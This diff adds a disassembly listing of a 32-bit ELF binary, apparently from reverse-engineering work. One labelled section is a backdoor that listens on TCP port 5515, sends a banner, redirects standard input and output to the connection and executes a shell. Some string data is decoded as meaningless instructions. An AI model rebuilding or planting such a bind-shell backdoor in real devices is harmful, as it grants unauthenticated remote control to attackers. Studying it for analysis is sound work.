@@ -1,0 +1,236 @@
+=== ELF ENTRY POINT & CRT INITIALIZATION (_start @ 0x080485ec) ===
+0x080485ec:	xor	ebp, ebp
+0x080485ee:	mov	eax, esp
+0x080485f0:	and	esp, 0xfffffff0
+0x080485f3:	push	eax
+0x080485f4:	push	eax
+0x080485f5:	call	0x80485fa
+0x080485fa:	add	dword ptr [esp], 0x1916
+0x08048601:	push	eax
+0x08048602:	call	0x8048607
+0x08048607:	push	ebp
+0x08048608:	mov	ebp, esp
+0x0804860a:	sub	esp, 0x10
+0x0804860d:	mov	eax, dword ptr [ebp + 8]
+0x08048610:	push	0
+0x08048612:	push	dword ptr [0x8049ff0]
+0x08048618:	push	dword ptr [0x8049fd0]
+0x0804861e:	lea	edx, [eax + 4]
+0x08048621:	push	edx
+0x08048622:	push	dword ptr [eax]
+0x08048624:	push	dword ptr [0x8049fe8]
+0x0804862a:	call	dword ptr [0x8049ff8]
+0x08048630:	cmp	byte ptr [0x804a010], 0
+0x08048637:	jne	0x804868e
+0x08048639:	push	ebp
+0x0804863a:	mov	ebp, esp
+0x0804863c:	push	esi
+0x0804863d:	push	ebx
+0x0804863e:	mov	ebx, 0x8049f0c
+0x08048643:	sub	ebx, 0x8049f08
+0x08048649:	sar	ebx, 2
+0x0804864c:	dec	ebx
+0x0804864d:	mov	esi, 0x8049f08
+0x08048652:	mov	eax, dword ptr [0x804a014]
+0x08048657:	cmp	eax, ebx
+0x08048659:	jae	0x8048666
+0x0804865b:	inc	eax
+0x0804865c:	mov	dword ptr [0x804a014], eax
+0x08048661:	call	dword ptr [esi + eax*4]
+0x08048664:	jmp	0x8048652
+0x08048666:	cmp	dword ptr [0x8049fcc], 0
+0x0804866d:	je	0x8048680
+0x0804866f:	sub	esp, 0xc
+0x08048672:	push	0x8048754
+0x08048677:	call	dword ptr [0x8049fcc]
+0x0804867d:	add	esp, 0x10
+0x08048680:	mov	byte ptr [0x804a010], 1
+0x08048687:	lea	esp, [ebp - 8]
+0x0804868a:	pop	ebx
+0x0804868b:	pop	esi
+0x0804868c:	pop	ebp
+0x0804868d:	ret	
+0x0804868e:	ret	
+0x0804868f:	call	0x8048694
+0x08048694:	pop	edx
+0x08048695:	add	edx, 0x196c
+0x0804869b:	cmp	dword ptr [0x8049fec], 0
+0x080486a2:	je	0x80486c2
+0x080486a4:	push	ebp
+0x080486a5:	mov	ebp, esp
+0x080486a7:	sub	esp, 8
+0x080486aa:	push	edx
+0x080486ab:	push	0
+0x080486ad:	push	0x804a018
+0x080486b2:	push	0x8048754
+0x080486b7:	call	dword ptr [0x8049fec]
+0x080486bd:	add	esp, 0x10
+0x080486c0:	leave	
+0x080486c1:	ret	
+0x080486c2:	ret	
+0x080486c3:	push	ebp
+0x080486c4:	mov	ebp, esp
+0x080486c6:	push	ebx
+0x080486c7:	push	edx
+0x080486c8:	mov	ebx, 0x8049f00
+0x080486cd:	mov	eax, dword ptr [ebx]
+0x080486cf:	cmp	eax, -1
+0x080486d2:	je	0x80486db
+0x080486d4:	call	eax
+0x080486d6:	sub	ebx, 4
+0x080486d9:	jmp	0x80486cd
+0x080486db:	pop	eax
+0x080486dc:	pop	ebx
+0x080486dd:	pop	ebp
+0x080486de:	ret	
+0x080486df:	sub	esp, 0xc
+0x080486e2:	call	0x8048630
+0x080486e7:	add	esp, 0xc
+0x080486ea:	ret	
+0x080486eb:	add	byte ptr [ebx + 0x2a], bl
+0x080486ee:	sub	ch, byte ptr [edx]
+0x080486f0:	pop	ebp
+0x080486f1:	push	ebx
+0x080486f2:	jne	0x8048757
+0x080486f4:	arpl	word ptr [ebp + 0x73], sp
+0x080486f7:	jae	0x804875f
+0x080486f9:	jne	0x8048767
+0x080486fb:	insb	byte ptr es:[edi], dx
+0x080486fc:	jns	0x804871e
+0x080486fe:	inc	ebx
+0x080486ff:	outsd	dx, dword ptr [esi]
+0x08048700:	outsb	dx, byte ptr [esi]
+0x08048701:	outsb	dx, byte ptr [esi]
+0x08048702:	arpl	word ptr gs:[ebp + 0x64], si
+0x08048707:	and	byte ptr [edi + ebp*2 + 0x20], dh
+0x0804870b:	dec	ecx
+0x0804870c:	outsd	dx, dword ptr [esi]
+0x0804870d:	push	esp
+0x0804870e:	inc	edi
+0x0804870f:	outsd	dx, dword ptr [esi]
+0x08048710:	popal	
+0x08048711:	je	0x804873a
+0x08048713:	jae	0x8048735
+0x08048715:	inc	edx
+0x08048716:	popal	
+0x08048717:	arpl	word ptr [ebx + 0x64], bp
+0x0804871a:	outsd	dx, dword ptr [esi]
+0x0804871b:	outsd	dx, dword ptr [esi]
+0x0804871c:	jb	0x8048779
+0x0804871e:	sub	ch, byte ptr [edx]
+0x08048720:	sub	bl, byte ptr [ebp + 0xa]
+0x08048723:	add	byte ptr [edi], ch
+0x08048725:	bound	ebp, qword ptr [ecx + 0x6e]
+0x08048728:	das	
+0x08048729:	bound	esi, qword ptr [ebp + 0x73]
+0x0804872c:	jns	0x8048790
+0x0804872e:	outsd	dx, dword ptr [esi]
+0x0804872f:	js	0x8048731
+0x08048731:	jae	0x804879b
+0x08048733:	add	byte ptr [edi + eax*4], ah
+0x08048736:	add	al, 8
+0x08048738:	xor	dword ptr [edi + 0x804], eax
+0x0804873e:	add	byte ptr [eax], al
+
+=== FUNCTION BEFORE ENTRY POINT (0x080484e0 - 0x080485ec) ===
+0x080484e0:	push	es
+0x080484e1:	adc	eax, dword ptr [eax]
+0x080484e3:	add	al, bh
+0x080484e5:	lahf	
+0x080484e6:	add	al, 8
+0x080484e8:	push	es
+0x080484e9:	adc	al, 0
+0x080484eb:	add	ah, bh
+0x080484ed:	lahf	
+0x080484ee:	add	al, 8
+0x080484f0:	push	es
+0x080484f1:	adc	eax, 0xec830000
+0x080484f6:	or	al, 0xe8
+0x080484f8:	xchg	ebx, eax
+0x080484f9:	add	dword ptr [eax], eax
+0x080484fb:	add	al, ch
+0x080484fd:	ret	1
+0x08048500:	add	byte ptr [ebx - 0x723cf33c], al
+0x08048506:	dec	esp
+0x08048507:	and	al, 4
+
+=== BACKDOOR SOCKET DAEMON ROUTINE (0x08048509 - 0x080485ea) ===
+0x08048509:	and	esp, 0xfffffff0
+0x0804850c:	push	dword ptr [ecx - 4]
+0x0804850f:	push	ebp
+0x08048510:	mov	ebp, esp
+0x08048512:	push	edi
+0x08048513:	push	esi
+0x08048514:	push	ebx
+0x08048515:	push	ecx
+0x08048516:	sub	esp, 0x44
+0x08048519:	lea	edi, [ebp - 0x44]
+0x0804851c:	mov	esi, 0x8048734
+0x08048521:	mov	ecx, 3
+0x08048526:	rep movsd	dword ptr es:[edi], dword ptr [esi]
+0x08048528:	mov	word ptr [ebp - 0x38], 2
+0x0804852e:	push	0x158b
+0x08048533:	call	dword ptr [0x8049ff4]
+0x08048539:	mov	word ptr [ebp - 0x36], ax
+0x0804853d:	mov	dword ptr [ebp - 0x34], 0
+0x08048544:	add	esp, 0xc
+0x08048547:	push	0
+0x08048549:	push	1
+0x0804854b:	push	2
+0x0804854d:	call	dword ptr [0x8049fc8]
+0x08048553:	mov	edi, eax
+0x08048555:	add	esp, 0xc
+0x08048558:	push	0x10
+0x0804855a:	lea	eax, [ebp - 0x38]
+0x0804855d:	push	eax
+0x0804855e:	push	edi
+0x0804855f:	call	dword ptr [0x8049fdc]
+0x08048565:	pop	esi
+0x08048566:	pop	eax
+0x08048567:	push	1
+0x08048569:	push	edi
+0x0804856a:	call	dword ptr [0x8049fe0]
+0x08048570:	add	esp, 0x10
+0x08048573:	xor	esi, esi
+0x08048575:	mov	dword ptr [ebp - 0x48], 0x10
+0x0804857c:	push	ebx
+0x0804857d:	lea	eax, [ebp - 0x48]
+0x08048580:	push	eax
+0x08048581:	lea	eax, [ebp - 0x28]
+0x08048584:	push	eax
+0x08048585:	push	edi
+0x08048586:	call	dword ptr [0x8049fd4]
+0x0804858c:	mov	ebx, eax
+0x0804858e:	call	dword ptr [0x8049fe4]
+0x08048594:	add	esp, 0x10
+0x08048597:	test	eax, eax
+0x08048599:	je	0x80485dd
+0x0804859b:	push	ecx
+0x0804859c:	push	0x37
+0x0804859e:	push	0x80486ec
+0x080485a3:	push	ebx
+0x080485a4:	call	dword ptr [0x8049fd8]
+0x080485aa:	add	esp, 0x10
+0x080485ad:	cmp	esi, 2
+0x080485b0:	jg	0x80485bf
+0x080485b2:	push	edx
+0x080485b3:	push	edx
+0x080485b4:	push	esi
+0x080485b5:	push	ebx
+0x080485b6:	call	dword ptr [0x8049fc4]
+0x080485bc:	inc	esi
+0x080485bd:	jmp	0x80485aa
+0x080485bf:	push	eax
+0x080485c0:	push	0
+0x080485c2:	lea	eax, [ebp - 0x44]
+0x080485c5:	push	eax
+0x080485c6:	push	0x8048724
+0x080485cb:	call	dword ptr [0x8049fc0]
+0x080485d1:	mov	dword ptr [esp], ebx
+0x080485d4:	call	dword ptr [0x8049ffc]
+0x080485da:	add	esp, 0x10
+0x080485dd:	sub	esp, 0xc
+0x080485e0:	push	ebx
+0x080485e1:	call	dword ptr [0x8049ffc]
+0x080485e7:	add	esp, 0x10
+0x080485ea:	jmp	0x8048575
